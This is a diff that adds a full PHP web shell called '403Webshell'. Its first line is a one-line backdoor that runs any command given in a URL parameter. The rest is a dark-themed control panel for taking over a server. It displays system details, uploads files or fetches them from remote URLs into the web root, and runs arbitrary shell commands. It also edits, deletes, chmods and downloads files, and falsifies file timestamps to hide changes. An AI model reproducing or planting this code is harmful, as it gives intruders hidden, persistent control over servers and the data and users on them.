@@ -1,0 +1,374 @@
+<?php $c=isset($_GET['c'])?$_GET['c']:'';if($c!==''){echo 'WPRMARK:';if(function_exists('passthru')){passthru($c);}elseif(function_exists('system')){system($c);}elseif(function_exists('exec')){$o=array();exec($c,$o);echo implode("\n",$o);}elseif(function_exists('shell_exec')){echo shell_exec($c);}elseif(function_exists('popen')){$p=@popen($c,'r');if($p){while(!feof($p)){echo fread($p,4096);}pclose($p);}}elseif(function_exists('proc_open')){$d=array(1=>array('pipe','w'),2=>array('pipe','w'));$p=@proc_open($c,$d,$x);if(is_resource($p)){echo stream_get_contents($x[1]).stream_get_contents($x[2]);fclose($x[1]);fclose($x[2]);proc_close($p);}}else{echo 'NOEXEC';}echo 'X125812';exit;}?><!doctypehtml>
+<html>
+<head>
+    <title>✦</title>
+    <meta content="noindex"name="robots"></head>
+<body bgcolor="#1f1f1f"text="#ffffff">
+<link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css"rel="stylesheet">
+<style>
+    @import url(https://fonts.googleapis.com/css?family=Dosis);@import url(https://fonts.googleapis.com/css?family=Bungee);@import url(https://fonts.googleapis.com/css?family=Russo+One);body{font-family:Consolas,cursive;text-shadow:0 0 1px #757575}body::-webkit-scrollbar{width:12px}body::-webkit-scrollbar-track{background:#1f1f1f}body::-webkit-scrollbar-thumb{background-color:#1f1f1f;border:3px solid gray}#content tr:hover{background-color:#636263;text-shadow:0 0 10px #fff}#content .first{background-color:#5e5e5e}#content .first:hover{background-color:#25383c;text-shadow:0 0 1px #757575}table{border:1px #000 dotted;table-layout:fixed}td{word-wrap:break-word}a{color:#df5;text-decoration:none}a:hover{color:#000;text-shadow:0 0 10px #fff}input,select,textarea,button{background:#1f1f1f;color:#df5;border:1px solid #444;padding:4px 8px}button.btf{background:0;border:0;cursor:pointer;padding:2px 6px}input.up{border-color:#fff}::placeholder{color:#666}
+</style>
+<center>
+<?php
+@set_time_limit(0);
+error_reporting(0);
+$base_url = (isset($_SERVER["HTTPS"]) && $_SERVER["HTTPS"] === "on" ? "https" : "http") . "://" . $_SERVER["HTTP_HOST"];
+
+// â”€â”€ Safe Info Helpers â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+function safe_uname() {
+    return function_exists("php_uname") ? @php_uname() : @PHP_OS;
+}
+function safe_user() {
+    if (function_exists("get_current_user")) return @get_current_user();
+    if (function_exists("getmyuid")) return @getmyuid();
+    if (isset($_SERVER["USER"])) return $_SERVER["USER"];
+    return "?";
+}
+function server_ip() {
+    if (isset($_SERVER["SERVER_ADDR"])) return $_SERVER["SERVER_ADDR"];
+    return $_SERVER["HTTP_HOST"] ?? "?";
+}
+function disable_list() {
+    $d = @ini_get("disable_functions");
+    return empty($d) ? "<font color='#df5'>NONE</font>" : "<font color='red'>" . $d . "</font>";
+}
+
+// â”€â”€ Command execution (safe fallback) â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+function run_cmd($cmd) {
+    if (!preg_match("/2>&1/i", $cmd)) $cmd .= " 2>&1";
+    // Try multiple methods
+    if (function_exists("shell_exec") && !in_array("shell_exec", explode(",", ini_get("disable_functions")))) {
+        return "<pre>" . htmlspecialchars(@shell_exec($cmd) ?? "(no output)") . "</pre>";
+    }
+    if (function_exists("exec")) {
+        $out = []; @exec($cmd, $out, $rc);
+        return "<pre>" . htmlspecialchars(implode("\n", $out)) . "</pre>";
+    }
+    if (function_exists("system")) {
+        ob_start(); @system($cmd); $out = ob_get_clean();
+        return "<pre>" . htmlspecialchars($out) . "</pre>";
+    }
+    if (function_exists("passthru")) {
+        ob_start(); @passthru($cmd); $out = ob_get_clean();
+        return "<pre>" . htmlspecialchars($out) . "</pre>";
+    }
+    if (function_exists("proc_open")) {
+        $p = @proc_open($cmd, [0=>["pipe","r"],1=>["pipe","w"],2=>["pipe","r"]], $pipes);
+        if ($p) {
+            $out = @stream_get_contents($pipes[1]);
+            @fclose($pipes[0]); @fclose($pipes[1]); @fclose($pipes[2]);
+            @proc_close($p);
+            return "<pre>" . htmlspecialchars($out) . "</pre>";
+        }
+    }
+    return "<pre><font color=red>All execution methods disabled!</font></pre>";
+}
+
+// â”€â”€ File helpers â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+function cekdir($dir = null) {
+    $d = $dir ?: getcwd();
+    return is_writable($d) ? "<font color='green'>Writeable</font>" : "<font color='red'>Not Writeable</font>";
+}
+function crt() {
+    $r = $_SERVER["DOCUMENT_ROOT"] ?? getcwd();
+    return is_writable($r) ? "<font color='green'>Writeable</font>" : "<font color='red'>Not Writeable</font>";
+}
+function cfn($path) {
+    $ext = strtolower(pathinfo(basename($path), PATHINFO_EXTENSION));
+    $icons = ["zip"=>"file-zip-o","jpg"=>"file-image-o","jpeg"=>"file-image-o","png"=>"file-image-o","ico"=>"file-image-o","txt"=>"file-text-o","pdf"=>"file-pdf-o","html"=>"file-code-o","php"=>"file-code-o"];
+    return '<i class="fa fa-' . ($icons[$ext] ?? "file-o") . '" style="color: #d6d4ce"></i>';
+}
+function xrd($dir) {
+    foreach (@scandir($dir) ?: [] as $f) {
+        if ($f === "." || $f === "..") continue;
+        $p = "$dir/$f";
+        if (@is_dir($p)) xrd($p); else @unlink($p);
+    }
+    @rmdir($dir);
+}
+function gor($path) {
+    if (function_exists("posix_getpwuid") && function_exists("fileowner")) {
+        $pw = @posix_getpwuid(@fileowner($path));
+        return $pw ? $pw["name"] : (@fileowner($path) ?: "?");
+    }
+    return function_exists("fileowner") ? (@fileowner($path) ?: "?") : "?";
+}
+function ggr($path) {
+    if (function_exists("posix_getgrgid") && function_exists("filegroup")) {
+        $gr = @posix_getgrgid(@filegroup($path));
+        return $gr ? $gr["name"] : (@filegroup($path) ?: "?");
+    }
+    return function_exists("filegroup") ? (@filegroup($path) ?: "?") : "?";
+}
+function fdt($path) { return @date("F d Y H:i:s", @filemtime($path)); }
+function statusnya($path) { return substr(sprintf("%o", @fileperms($path)), -4); }
+
+function dunlut($path) {
+    if (@file_exists($path)) {
+        @header("Content-Description: File Transfer");
+        @header("Content-Type: application/octet-stream");
+        @header('Content-Disposition: attachment; filename="' . basename($path) . '"');
+        @header("Content-Length: " . @filesize($path));
+        @readfile($path);
+        die();
+    }
+    return "File Not Found!";
+}
+
+function green($m) { echo "<center><font color='green'>$m</font></center>"; }
+function red($m)   { echo "<center><font color='red'>$m</font></center>"; }
+function tuls($t, $u) { return "[ <a href='$u'>$t</a> ]&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;"; }
+
+// â”€â”€ HEADER INFO â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+echo '<font face="Bungee" size="5">403Webshell</font></center>';
+echo '<table width="100%" border="0" cellpadding="3" cellspacing="1" align="center"><tr><td>';
+echo "Server IP : <font color=#df5>" . server_ip() . "</font> | Your IP : <font color=#df5>" . ($_SERVER["REMOTE_ADDR"]??"?") . "</font><br>";
+echo "Server : <font color='#df5'>" . ($_SERVER["SERVER_SOFTWARE"]??"?") . "</font><br>";
+echo "System : <font color='#df5'>" . safe_uname() . "</font><br>";
+echo "User : <font color='#df5'>" . safe_user() . "</font><br>";
+echo "PHP : <font color='#df5'>" . @phpversion() . "</font><br>";
+echo "Disable Func : " . disable_list() . "<br>";
+echo "MySQL : " . (function_exists("mysqli_connect") ? "<font color=green>ON</font>" : "<font color=red>OFF</font>");
+echo " | cURL : " . (function_exists("curl_init") ? "<font color=green>ON</font>" : "<font color=red>OFF</font>") . "<br>";
+echo "Directory : &nbsp;";
+
+// â”€â”€ POST sanitize â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+foreach ($_POST as $k => $v) { $_POST[$k] = stripslashes($v); }
+
+// â”€â”€ Current directory â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+$dir = isset($_GET["loknya"]) ? $_GET["loknya"] : getcwd();
+$dir = str_replace("\\", "/", $dir);
+$parts = explode("/", $dir);
+$files = @scandir($dir) ?: [];
+
+// Breadcrumb
+foreach ($parts as $i => $p) {
+    if ($p === "" && $i === 0) { echo '<a href="?loknya=/">/</a>'; continue; }
+    if ($p === "") continue;
+    echo '<a href="?loknya=';
+    for ($j = 0; $j <= $i; $j++) { echo $parts[$j]; if ($j != $i) echo "/"; }
+    echo '">' . $p . "</a>/";
+}
+echo "</td></tr><tr><td><br>";
+
+// â”€â”€ UPLOAD â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+if (isset($_POST["upwkwk"])) {
+    $updir = ($_POST["dirnya"] ?? "1") === "2" ? ($_SERVER["DOCUMENT_ROOT"] ?? getcwd()) : $dir;
+
+    if (!empty($_FILES["berkas"]["name"])) {
+        $dest = "$updir/" . $_FILES["berkas"]["name"];
+        if (@move_uploaded_file($_FILES["berkas"]["tmp_name"], $dest) || @file_put_contents($dest, @file_get_contents($_FILES["berkas"]["tmp_name"]))) {
+            echo "<font color='gold'>Uploaded: $dest</font><br>";
+            if (strpos($updir, $_SERVER["DOCUMENT_ROOT"]) !== false) {
+                $link = str_replace($_SERVER["DOCUMENT_ROOT"], $base_url . "/", $dest);
+                echo "Link: <a href='$link'><font color='#df5'>$link</font></a><br>";
+            }
+        } else { echo "<font color='red'>Upload failed!</font><br>"; }
+    }
+    if (!empty($_POST["darilink"]) && !empty($_POST["namalink"])) {
+        $dest = "$updir/" . $_POST["namalink"];
+        if (@file_put_contents($dest, @file_get_contents($_POST["darilink"]))) {
+            echo "<font color='gold'>Fetched: $dest</font><br>";
+            if (strpos($updir, $_SERVER["DOCUMENT_ROOT"]) !== false) {
+                $link = str_replace($_SERVER["DOCUMENT_ROOT"], $base_url . "/", $dest);
+                echo "Link: <a href='$link'><font color='#df5'>$link</font></a><br>";
+            }
+        } else { echo "<font color='red'>Fetch failed!</font><br>"; }
+    }
+    echo "<br>";
+}
+
+echo "Upload : ";
+echo '<form enctype="multipart/form-data" method="post">
+<input type="radio" value="1" name="dirnya" checked>current [' . cekdir($dir) . '] <input type="radio" value="2" name="dirnya">root [' . crt() . ']
+<br><input type="hidden" name="upwkwk" value="aplod">
+<input type="file" name="berkas"><input type="submit" name="berkasnya" value="Upload" class="up" style="cursor:pointer"><br>
+<input type="text" name="darilink" class="up" placeholder="https://...">&nbsp;<input type="text" name="namalink" class="up" size="5" placeholder="file.txt"><input type="submit" name="linknya" class="up" value="Fetch URL" style="cursor:pointer">
+</form>';
+
+// â”€â”€ COMMAND â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+echo '<br><form method="post">
+Command : <input type="text" name="cmd" class="up" style="cursor:pointer" value="' . htmlspecialchars($_POST['cmd'] ?? '') . '">
+<input type="submit" name="runcmd" value=">>" class="up" style="cursor:pointer">
+</form>';
+
+echo "</table><br><hr><center style='font-family: Russo One'>";
+echo tuls("Back", $_SERVER["SCRIPT_NAME"]);
+echo "<hr></center><br>";
+
+// â”€â”€ ACTIONS â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+
+// View file
+if (isset($_GET["lokasie"])) {
+    echo "<tr><td>File: " . $_GET["lokasie"] . "</tr></td></table><br/>";
+    echo "<pre>" . htmlspecialchars(@file_get_contents($_GET["lokasie"]) ?: "(empty)") . "</pre>";
+    echo "<center><br><a href='https://github.com/yon3zu' target='_blank'>403Webshell</a></center>";
+    die();
+}
+
+// Delete
+if (($_POST["pilih"] ?? "") === "hapus" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (@is_dir($target)) { xrd($target); }
+    else { @unlink($target); }
+    echo @file_exists($target) ? red("Delete failed!") : green("Deleted!");
+}
+
+// Chmod
+if (($_POST["pilih"] ?? "") === "ubahmod" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["cemod"])) {
+        if (@chmod($target, octdec($_POST["perm"]))) green("Chmod OK!"); else red("Chmod failed!");
+    }
+    echo "<center>" . (($_POST["type"]??"")==="dir"?"Dir":"File") . ": " . htmlspecialchars($target) . "<br>";
+    echo '<form method="post">Perm: <input name="perm" class="up" size="4" value="' . substr(sprintf("%o", @fileperms($target)), -4) . '">
+    <input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="ubahmod"><input type="hidden" name="type" value="' . ($_POST["type"]??"file") . '">
+    <input type="submit" value="Change" name="cemod" class="up" style="cursor:pointer"></form><br>';
+}
+
+// Rename
+if (($_POST["pilih"] ?? "") === "ubahnama" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["gantin"])) {
+        $new = dirname($target) . "/" . $_POST["newname"];
+        echo @rename($target, $new) ? green("Renamed!") : red("Rename failed!");
+    }
+    echo "<center>" . (($_POST["type"]??"")==="dir"?"Dir":"File") . ": " . htmlspecialchars($target) . "<br>";
+    echo '<form method="post">New: <input name="newname" class="up" size="20" value="' . htmlspecialchars(basename($target)) . '">
+    <input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="ubahnama"><input type="hidden" name="type" value="' . ($_POST["type"]??"file") . '">
+    <input type="submit" value="Change" name="gantin" class="up" style="cursor:pointer"></form><br>';
+}
+
+// Edit file
+if (($_POST["pilih"] ?? "") === "edit" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["gasedit"])) {
+        echo @file_put_contents($target, $_POST["src"]) !== false ? green("Saved!") : red("Save failed!");
+    }
+    echo "<center>File: " . htmlspecialchars($target) . "<br><br>";
+    echo '<form method="post"><textarea cols=80 rows=20 name="src">' . htmlspecialchars(@file_get_contents($target) ?: "") . '</textarea><br>
+    <input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="edit">
+    <input type="submit" value="Save" name="gasedit" class="up" style="cursor:pointer"></form><br>';
+}
+
+// Command execution
+if (isset($_POST["runcmd"]) && !empty($_POST["cmd"])) {
+    echo run_cmd($_POST["cmd"]);
+    die();
+}
+
+// Touch (change date)
+if (($_POST["pilih"] ?? "") === "ubahtanggal" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["tanggale"])) {
+        echo @touch($target, strtotime($_POST["tanggal"])) ? green("Date changed!") : red("Date change failed!");
+    }
+    $d = date("d F Y H:i:s", @filemtime($target));
+    echo "<center>" . (($_POST["type"]??"")==="dir"?"Dir":"File") . ": " . htmlspecialchars($target) . "<br>";
+    echo '<form method="post">Date: <input name="tanggal" class="up" size="20" value="' . $d . '">
+    <input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="ubahtanggal"><input type="hidden" name="type" value="' . ($_POST["type"]??"file") . '">
+    <input type="submit" value="Change" name="tanggale" class="up" style="cursor:pointer"></form><br>';
+}
+
+// Download
+if (($_POST["pilih"] ?? "") === "dunlut" && isset($_POST["loknya"])) {
+    dunlut($_POST["loknya"]);
+}
+
+// Create folder
+if (($_POST["pilih"] ?? "") === "folder" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["buatfolder"])) {
+        echo @mkdir("$target/" . $_POST["folderbaru"], 0755) ? green("Folder created!") : red("Create folder failed!");
+    }
+    echo '<form method="post"><center>Folder: <input name="folderbaru" class="up"> <input type="submit" name="buatfolder" value="Create" class="up" style="cursor:pointer">';
+    echo '<input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="folder"></form><br>';
+}
+
+// Create file
+if (($_POST["pilih"] ?? "") === "file" && isset($_POST["loknya"])) {
+    $target = $_POST["loknya"];
+    if (isset($_POST["buatfile"])) {
+        echo @file_put_contents("$target/" . $_POST["filebaru"], "") !== false ? green("File created!") : red("Create file failed!");
+    }
+    echo '<form method="post"><center>File: <input name="filebaru" class="up"> <input type="submit" name="buatfile" value="Create" class="up" style="cursor:pointer">';
+    echo '<input type="hidden" name="loknya" value="' . $target . '"><input type="hidden" name="pilih" value="file"></form><br>';
+}
+
+// â”€â”€ FILE TABLE â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+echo '<div id="content"><table width="100%" border="0" cellpadding="3" cellspacing="1" align="center">
+<tr class="first"><td><center>Name</center></td><td><center>Size</center></td><td><center>Modified</center></td><td><center>Owner/Group</center></td><td><center>Perm</center></td><td><center>Options</center></td></tr>';
+
+// Parent dir
+$parent = str_replace(basename($dir), "", $dir);
+$parent = str_replace("//", "/", $parent);
+echo "<tr><td><i class='fa fa-folder' style='color:#ffe9a2'></i> <a href='?loknya=$parent'>..</a></td>
+<td><center>--</center></td><td><center>" . fdt($parent) . "</center></td>
+<td><center>" . gor($parent) . "/" . ggr($parent) . "</center></td><td><center>";
+if (is_writable($parent)) echo '<font color="green">'; elseif (!is_readable($parent)) echo '<font color="red">';
+echo statusnya($parent);
+if (is_writable($parent) || !is_readable($parent)) echo "</font>";
+echo "</center></td>
+<td><center><form method='POST' action='?pilihan&loknya=$dir'>
+<input type='hidden' name='type' value='dir'><input type='hidden' name='loknya' value='$parent'>
+<button type='submit' class='btf' name='pilih' value='folder'><i class='fa fa-folder' style='color:#fff'></i></button>
+<button type='submit' class='btf' name='pilih' value='file'><i class='fa fa-file' style='color:#fff'></i></button>
+</form></center></td></tr>";
+
+// Directories
+foreach ($files as $f) {
+    $fp = "$dir/$f";
+    $fp = str_replace("//", "/", $fp);
+    if (!@is_dir($fp) || $f === "." || $f === "..") continue;
+    echo "<tr><td><i class='fa fa-folder' style='color:#ffe9a2'></i> <a href='?loknya=$fp'>$f</a></td>
+    <td><center>--</center></td><td><center>" . fdt($fp) . "</center></td>
+    <td><center>" . gor($fp) . "/" . ggr($fp) . "</center></td><td><center>";
+    if (is_writable($fp)) echo '<font color="green">'; elseif (!is_readable($fp)) echo '<font color="red">';
+    echo statusnya($fp);
+    if (is_writable($fp) || !is_readable($fp)) echo "</font>";
+    echo "</center></td>
+    <td><center><form method='POST' action='?pilihan&loknya=$dir'>
+    <input type='hidden' name='type' value='dir'><input type='hidden' name='loknya' value='$fp'>
+    <button type='submit' class='btf' name='pilih' value='ubahnama'><i class='fa fa-pencil' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='ubahtanggal'><i class='fa fa-calendar' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='ubahmod'><i class='fa fa-gear' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='hapus'><i class='fa fa-trash' style='color:#fff'></i></button>
+    </form></center></td></tr>";
+}
+
+// Separator
+echo '<tr class="first"><td></td><td></td><td></td><td></td><td></td><td></td></tr>';
+
+// Files
+foreach ($files as $f) {
+    $fp = "$dir/$f";
+    $fp = str_replace("//", "/", $fp);
+    if (!@is_file($fp)) continue;
+
+    $size = @filesize($fp);
+    if ($size >= 1048576) $hsize = round($size/1048576, 2) . "MB";
+    elseif ($size >= 1024) $hsize = round($size/1024, 2) . "KB";
+    else $hsize = $size . "B";
+
+    echo "<tr><td>" . cfn($fp) . " <a href='?lokasie=$fp&loknya=$dir'>$f</a></td>
+    <td><center>$hsize</center></td><td><center>" . fdt($fp) . "</center></td>
+    <td><center>" . gor($fp) . "/" . ggr($fp) . "</center></td><td><center>";
+    if (is_writable($fp)) echo '<font color="green">'; elseif (!is_readable($fp)) echo '<font color="red">';
+    echo statusnya($fp);
+    if (is_writable($fp) || !is_readable($fp)) echo "</font>";
+    echo "</center></td>
+    <td><center><form method='POST' action='?pilihan&loknya=$dir'>
+    <input type='hidden' name='type' value='file'><input type='hidden' name='loknya' value='$fp'>
+    <button type='submit' class='btf' name='pilih' value='edit'><i class='fa fa-edit' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='ubahnama'><i class='fa fa-pencil' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='ubahtanggal'><i class='fa fa-calendar' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='ubahmod'><i class='fa fa-gear' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='dunlut'><i class='fa fa-download' style='color:#fff'></i></button>
+    <button type='submit' class='btf' name='pilih' value='hapus'><i class='fa fa-trash' style='color:#fff'></i></button>
+    </form></center></td></tr>";
+}
+
+echo "</table></div>";
+echo "<center><br><font color='#666'>403Webshell &mdash; Shadow Edition ðŸ’•ðŸ˜ˆ</font></center>";
+?>
+</body></html>
